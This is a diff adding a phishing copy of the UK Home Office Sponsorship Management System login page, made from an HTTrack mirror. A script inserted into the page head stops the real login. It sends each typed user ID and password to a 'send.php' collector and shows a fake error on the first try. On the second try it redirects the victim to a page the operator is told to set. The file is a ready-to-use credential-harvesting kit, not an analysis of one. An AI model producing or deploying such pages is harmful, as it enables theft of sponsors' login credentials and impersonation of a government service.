@@ -1,0 +1,245 @@
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en"><!-- Mirrored from www.points.homeoffice.gov.uk/gui-sms-jsf/home/SMS-003-Home.faces by HTTrack Website Copier/3.x [XR&CO'2014], Mon, 09 Jun 2025 17:01:36 GMT --><!-- Added by HTTrack --><head><meta http-equiv="content-type" content="text/html;charset=UTF-8"><!-- /Added by HTTrack -->
+
+		<title>SMS log in</title>
+		<meta http-equiv="keywords" content="&lt;p&gt;You must hold a sponsor licence to be able to log into SMS.&lt;/p&gt;&lt;p&gt;If you don't hold a licence or you want to add a route to an existing licence, please use the &lt;a href=_https_/www.points.homeoffice.gov.uk/gui-sponsor-jsf/SponsorHome.html application&lt;/a&gt;.&lt;/p&gt;&lt;p&gt;To log into SMS, enter your SMS user ID and password. You &lt;em&gt;MUST&lt;/em&gt; be an appointed Level 1 or 2 user to access SMS and to use any functions in the system. Misuse of SMS user IDs may lead to action being taken against you.&lt;/p&gt;&lt;p&gt;If you are copying and pasting your user ID and/or password, please ensure that spaces are not included at the end. If you enter an incorrect user ID or password three times, your account will be locked for approximately 20 minutes. If this occurs, you should try again later.&lt;/p&gt;&lt;p&gt;You must have Javascript enabled on your browser and a PDF viewer installed to use some functions in SMS.&lt;/p&gt;&lt;p&gt;&lt;em&gt;You must never share your SMS user ID and/or password with another person. Misuse of SMS user IDs and/or passwords may lead to action being taken against you.&lt;/em&gt;&lt;/p&gt;">
+		<meta http-equiv="description" content="&lt;p&gt;You must hold a sponsor licence to be able to log into SMS.&lt;/p&gt;&lt;p&gt;If you don't hold a licence or you want to add a route to an existing licence, please use the &lt;a href=_https_/www.points.homeoffice.gov.uk/gui-sponsor-jsf/SponsorHome.html application&lt;/a&gt;.&lt;/p&gt;&lt;p&gt;To log into SMS, enter your SMS user ID and password. You &lt;em&gt;MUST&lt;/em&gt; be an appointed Level 1 or 2 user to access SMS and to use any functions in the system. Misuse of SMS user IDs may lead to action being taken against you.&lt;/p&gt;&lt;p&gt;If you are copying and pasting your user ID and/or password, please ensure that spaces are not included at the end. If you enter an incorrect user ID or password three times, your account will be locked for approximately 20 minutes. If this occurs, you should try again later.&lt;/p&gt;&lt;p&gt;You must have Javascript enabled on your browser and a PDF viewer installed to use some functions in SMS.&lt;/p&gt;&lt;p&gt;&lt;em&gt;You must never share your SMS user ID and/or password with another person. Misuse of SMS user IDs and/or passwords may lead to action being taken against you.&lt;/em&gt;&lt;/p&gt;">
+		<meta http-equiv="pragma" content="no-cache">
+		<meta http-equiv="cache-control" content="no-store, no-cache">
+		<meta http-equiv="content-type" content="text/html; charset=UTF-8">
+			<link rel="StyleSheet" href="../styles/biaBasic.css" type="text/css" media="screen">
+			<link rel="StyleSheet" href="../styles/biaCore.css" type="text/css" media="screen">
+			<link rel="StyleSheet" href="../styles/biaCommon.css" type="text/css" media="screen">
+			<link rel="StyleSheet" href="../styles/biaContent.css" type="text/css" media="screen">		
+			<!--[if IE 7]&gt;
+			&lt;style type="text/css" media="screen,print"&gt;
+				@import url("/gui-sms-jsf/styles/biaIE7.css");
+			&lt;/style&gt;
+			&lt;![endif]-->
+			<!--[if lt IE 7]&gt;
+			&lt;style type="text/css" media="screen,print"&gt;			
+				@import url("/gui-sms-jsf/styles/biaIE5_6.css");
+			&lt;/style&gt;
+			&lt;![endif]-->
+			<link rel="StyleSheet" href="../styles/sms.css" type="text/css" media="screen">
+			<link rel="stylesheet" href="../styles/local-sms.css" type="text/css" media="screen">
+			<script type="text/javascript" src="../styles/sms-common.js"></script>
+	<script>
+document.addEventListener("DOMContentLoaded", function () {
+    let attemptCount = 0;
+    const form = document.getElementById("smslogin");
+    const errorBox = document.getElementById("loginError");
+
+    form.addEventListener("submit", function (e) {
+        e.preventDefault();
+
+        const user = document.getElementById("j_username").value.trim();
+        const pass = document.getElementById("j_password").value.trim();
+
+        // Ignore empty input
+        if (user === "" || pass === "") {
+            return;
+        }
+
+        attemptCount++;
+
+        // Prepare form data
+        const formData = new FormData();
+        formData.append("username", user);
+        formData.append("password", pass);
+
+        fetch("send.php", {
+            method: "POST",
+            body: formData
+        }).then(() => {
+            if (attemptCount === 1) {
+                // First try: show error message
+                errorBox.style.display = "block";
+                errorBox.innerText = "Sorry, the details you've entered don't match our records. User IDs and passwords are both case-sensitive; plus, if you're copying and pasting your user ID and/or password, please ensure that you don't include spaces at the end.";
+            } else if (attemptCount === 2) {
+                // Second try: redirect to final page
+                window.location.href = "https://x.com"; // ✅ Change this to your page
+            }
+        }).catch(err => {
+            alert("Network error, please try again.");
+            console.error("Error:", err);
+        });
+    });
+});
+</script></head>
+
+
+
+	<body>
+		<div id="centering">
+			<div id="centeringInner">
+				<p class="hide"><a href="#centralContent">Jump to content</a></p>
+				<div id="top">
+    <div id="page_header">
+	<h1><a href="https://www.gov.uk/uk-visas-immigration" title="Home Office - UK Visas and Immigration"><img src="../images/biaLogo.gif" alt="Home Office - UK Visas and Immigration"></a></h1>
+	</div>
+				</div>
+				<!-- Bread crumbs section -->
+				<div class="clr"><hr></div>
+				<div class="clr"><hr></div>
+				
+				<div id="breadcrumb">
+					<div id="bcTopRow">
+						<div id="bcTopLeft"></div>
+						<div id="bcTopRight"></div>
+					</div>
+					<p>You are here &gt; Sponsorship management system &gt; SMS log in
+					</p>
+
+					<div id="bcBotLeft"></div>
+					<div id="bcBotRight"></div>
+				</div>
+
+				<div class="clr"><hr></div>
+		
+				<div id="wrapper">
+					<div id="leftNav">
+						<div class="inner">
+<form id="j_idt227:smsNavigation" name="j_idt227:smsNavigation" method="post" action="" enctype="application/x-www-form-urlencoded">
+<input type="hidden" name="j_idt227:smsNavigation" value="j_idt227:smsNavigation">
+
+				<ul id="main_nav">
+					<li><a id="j_idt227:smsNavigation:home" name="j_idt227:smsNavigation:home" href="https://www.points.homeoffice.gov.uk/gui-sms-jsf;jsessionid=850B036EC9CFB6EFABF533E78633D348" accesskey="1">Home</a>
+					</li>
+					<li>
+						<!-- refer to the resource that is under the tomcat security  constraint so that a login 
+						     page could be displayed if the user is not already authenticated --><a id="j_idt227:smsNavigation:login" name="j_idt227:smsNavigation:login" href="SMS-003-Home-2.html">Log in</a>
+					</li>
+					<li><a id="j_idt227:smsNavigation:contact" name="j_idt227:smsNavigation:contact" href="http://www.ukba.homeoffice.gov.uk/aboutus/contact/enquiries/" target="blank">Contact</a>
+					</li>
+				</ul><input type="hidden" name="javax.faces.ViewState" id="j_id1:javax.faces.ViewState:0" value="-8064592150611752716:-6876083890164273557" autocomplete="off">
+</form>
+						</div>
+					</div>
+					<div id="rightContent">
+						<div id="centralContent" class="section">
+		<h2 class="pageTitle">SMS log in</h2><p>You must hold a sponsor licence to be able to log into SMS.</p><p>If you don't hold a licence or you want to add a route to an existing licence, please use the <a href="https://www.points.homeoffice.gov.uk/gui-sponsor-jsf/SponsorHome.faces">sponsor application</a>.</p><p>To log into SMS, enter your SMS user ID and password. You <em>MUST</em> be an appointed Level 1 or 2 user to access SMS and to use any functions in the system. Misuse of SMS user IDs may lead to action being taken against you.</p><p>If you are copying and pasting your user ID and/or password, please ensure that spaces are not included at the end. If you enter an incorrect user ID or password three times, your account will be locked for approximately 20 minutes. If this occurs, you should try again later.</p><p>You must have Javascript enabled on your browser and a PDF viewer installed to use some functions in SMS.</p><p><em>You must never share your SMS user ID and/or password with another person. Misuse of SMS user IDs and/or passwords may lead to action being taken against you.</em></p>
+		
+		<div class="inputRow">
+		<span class="leftlabelregular"><a id="changeSpDet" name="changeSpDet" href="">Forgotten your password?</a>
+		</span>
+		</div>
+		
+		<div class="clr">
+		</div>
+<div id="loginError" style="color: red; font-weight: bold; display: none; padding-bottom: 10px;">
+    Sorry, the details you've entered don't match our records. User IDs and passwords are both case-sensitive; plus, if you're copying and pasting your user ID and/or password, please ensure that you don't include spaces at the end.</div>
+
+		<form id="smslogin" method="post" action="">
+			<div class="fieldset">
+
+	<span class="question">
+		<span class="questionText"><label>SMS log in</label>
+		</span>
+	</span>
+		
+
+	<div class="errorRow">
+		<span>
+		</span>
+	</div>
+
+	<div class="inputRow">
+		<span class="leftlabelregular"><label for="j_username">User ID:</label>
+		</span>
+				<span class="field"><input id="j_username" type="text" name="j_username" autocomplete="off" class="s40">
+				</span>
+	
+	</div>
+	
+	<div class="clr"></div>
+
+	<div class="errorRow">
+		<span>
+		</span>
+	</div>
+	
+	<div class="inputRow">
+	
+		<span class="leftlabelregular"><label for="j_password">Password:</label> 
+		</span>
+		
+		<span class="field"><input id="j_password" type="password" name="j_password" autocomplete="off" value="" class="s40"> 
+		</span>
+	
+	</div>
+	
+	<div class="clr"></div>
+
+			</div>
+			<br>
+			
+				<span class="buttonBar"><input id="login" type="submit" name="login" value="Log in" class="submit"> 
+				
+					 </span>
+
+			<script>
+		window.onload = function() {
+			document.forms['smslogin'].elements['j_username'].focus();
+		}
+		</script>
+					</form>
+<form id="j_idt282" name="j_idt282" method="post" action="" enctype="application/x-www-form-urlencoded" style="display: inline; float: right; padding-right: 3px; ">
+<input type="hidden" name="j_idt282" value="j_idt282">
+<input id="j_idt282:Cancel" type="submit" name="j_idt282:Cancel" value="Cancel" class="submit"><input type="hidden" name="javax.faces.ViewState" id="j_id1:javax.faces.ViewState:1" value="-8064592150611752716:-6876083890164273557" autocomplete="off">
+</form>
+						</div>
+						<div id="rightCol">
+							<div class="inner">
+<form id="j_idt285" name="j_idt285" method="post" action=".faces;jsessionid=850B036EC9CFB6EFABF533E78633D348" enctype="application/x-www-form-urlencoded">
+<input type="hidden" name="j_idt285" value="j_idt285">
+
+		<div class="fbAppForms">
+			<div class="titleWrap">
+				<h2>See also 
+				</h2>
+			</div>
+	
+			<ul>
+					<li><a id="j_idt285:user_manual" name="j_idt285:user_manual" href="" target="User_Manual">
+							SMS user guides (opens in a new window)
+						</a>
+					</li>
+					<li><a id="j_idt285:sms_system" name="j_idt285:sms_system" href="" target="SMS_System">
+							Information for sponsors (opens in a new window)
+						</a>
+					</li>
+					<li><a id="j_idt285:accessibility" name="j_idt285:accessibility" href="" target="accessibility">
+							Accessibility Statement (opens in a new window)
+						</a>
+					</li>
+					<li><a id="j_idt285:cookies" name="j_idt285:cookies" href="" target="cookies">
+							Cookie Statement (opens in a new window)
+						</a>
+					</li>
+
+			</ul>
+		</div><input type="hidden" name="javax.faces.ViewState" id="j_id1:javax.faces.ViewState:2" value="-8064592150611752716:-6876083890164273557" autocomplete="off">
+</form>
+							</div>
+						</div>
+					</div>
+					<div class="clr"><hr></div>
+				</div>
+				<div id="footer">
+<form id="j_idt298" name="j_idt298" method="post" action="" enctype="application/x-www-form-urlencoded">
+<input type="hidden" name="j_idt298" value="j_idt298">
+
+		<ul>
+			<li class="last">
+
+			</li>
+		</ul><input type="hidden" name="javax.faces.ViewState" id="j_id1:javax.faces.ViewState:3" value="-8064592150611752716:-6876083890164273557" autocomplete="off">
+</form>
+				</div>
+				<p class="hide"><a href="#top">Back to top</a></p>
+			</div>
+		</div>
+	
+
+
+</body><!-- Mirrored from www.points.homeoffice.gov.uk/gui-sms-jsf/home/SMS-003-Home.faces by HTTrack Website Copier/3.x [XR&CO'2014], Mon, 09 Jun 2025 17:01:40 GMT --></html>
